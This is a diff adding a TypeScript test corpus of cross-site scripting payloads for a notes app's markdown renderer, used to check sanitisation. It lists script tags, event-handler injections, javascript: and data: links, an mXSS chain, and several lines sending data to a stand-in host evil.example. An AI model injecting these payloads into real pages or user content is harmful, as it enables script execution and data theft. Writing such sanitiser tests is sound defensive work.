@@ -1,0 +1,36 @@
+/** The XSS corpus SECURITY.md talks about, as data so the test and the document cannot drift apart.
+ *  Every entry is a string a note could contain: a user could paste it, a model could answer with it,
+ *  or an imported backup could carry it. `lib/markdown.test.ts` renders each one through
+ *  `renderMarkdown()` and inspects the result as a DOM. */
+export type Payload = { name: string; note: string };
+
+export const XSS_CORPUS: Payload[] = [
+  { name: "raw script element", note: "before\n\n<script>alert(1)</script>\n\nafter" },
+  { name: "img with onerror", note: '<img src="x" onerror="alert(1)">' },
+  { name: "svg with onload", note: '<svg onload="alert(1)"></svg>' },
+  { name: "iframe to javascript:", note: '<iframe src="javascript:alert(1)"></iframe>' },
+  { name: "style element", note: "<style>body{background:url('javascript:alert(1)')}</style>" },
+  { name: "form that posts elsewhere", note: '<form action="https://evil.example/steal"><input name="q"></form>' },
+  { name: "object with javascript: data", note: '<object data="javascript:alert(1)"></object>' },
+  { name: "base href hijack", note: '<base href="https://evil.example/">' },
+  { name: "template with onerror", note: "<template><img src=x onerror=alert(1)></template>" },
+  { name: "math mXSS chain", note: "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>" },
+  { name: "markdown link to javascript:", note: "[click me](javascript:alert(1))" },
+  { name: "html anchor to javascript:", note: '<a href="javascript:alert(1)">click me</a>' },
+  { name: "vbscript link", note: "[click me](vbscript:msgbox(1))" },
+  { name: "data:text/html link", note: "[click me](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)" },
+  { name: "mixed-case javascript:", note: "[click me](JaVaScRiPt:alert(1))" },
+  { name: "whitespace inside javascript:", note: "[click me](<java\nscript:alert(1)>)" },
+  { name: "leading spaces before javascript:", note: '<a href="  javascript:alert(1)">click me</a>' },
+  { name: "remote image as a data leak", note: "![leak](https://evil.example/pixel.png?note=secret)" },
+  { name: "fake wikilink span with onclick", note: '<span class="wikilink" data-wiki="x" onclick="alert(1)">fake</span>' },
+  { name: "script inside a wikilink target", note: "[[<script>alert(1)</script>]]" },
+  { name: "onclick inside a real wikilink", note: '[[Ideas" onclick="alert(1)]]' },
+  { name: "details with ontoggle", note: '<details open ontoggle="alert(1)">x</details>' },
+  { name: "input with autofocus onfocus", note: '<input autofocus onfocus="alert(1)">' },
+  { name: "body with onload", note: '<body onload="alert(1)">x</body>' },
+  { name: "video source onerror", note: '<video><source onerror="alert(1)"></video>' },
+  { name: "comment break-out", note: "<!--><script>alert(1)</script>-->" },
+  { name: "style attribute with javascript: url", note: '<div style="background:url(javascript:alert(1))">x</div>' },
+  { name: "image alt text closing the attribute", note: '!["><img src=x onerror=alert(1)>](x)' },
+];
